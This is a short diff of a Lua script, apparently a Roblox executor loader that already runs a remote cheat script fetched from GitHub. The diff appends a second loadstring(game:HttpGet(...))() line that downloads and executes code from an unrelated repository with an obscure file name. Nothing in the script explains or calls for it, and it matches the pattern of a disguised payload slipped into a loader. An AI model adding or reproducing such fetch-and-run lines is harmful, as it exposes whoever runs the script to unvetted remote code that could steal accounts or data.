@@ -10,3 +10,6 @@ local Settings = {
 }
 
 loadstring(game:HttpGet("https://raw.githubusercontent.com/tlredz/Scripts/refs/heads/main/main.luau"))(Settings)
+
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/angelsangel939-debug/hi-/refs/heads/main/something%5D"))()
